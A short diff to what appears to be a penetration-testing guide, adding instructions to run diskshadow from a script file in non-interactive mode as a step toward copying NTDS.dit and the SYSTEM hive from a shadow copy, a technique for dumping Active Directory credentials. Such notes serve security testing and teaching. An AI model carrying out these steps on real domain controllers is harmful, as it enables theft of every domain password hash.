@@ -171,6 +171,12 @@ DISKSHADOW> end backup
 DISKSHADOW> exit
 ```
 
+**or Create a plain text file (for example, `c:\windows\temp\shadow.txt`
+) and remove the `DISKSHADOW>` prefix from each line.
+```powershell
+diskshadow.exe /s c:\windows\temp\shadow.txt
+```
+this is for non interactive mode
 **Step 2: Copy NTDS.dit and SYSTEM hive**
 ```powershell
 # Copy from the exposed shadow drive (E:)
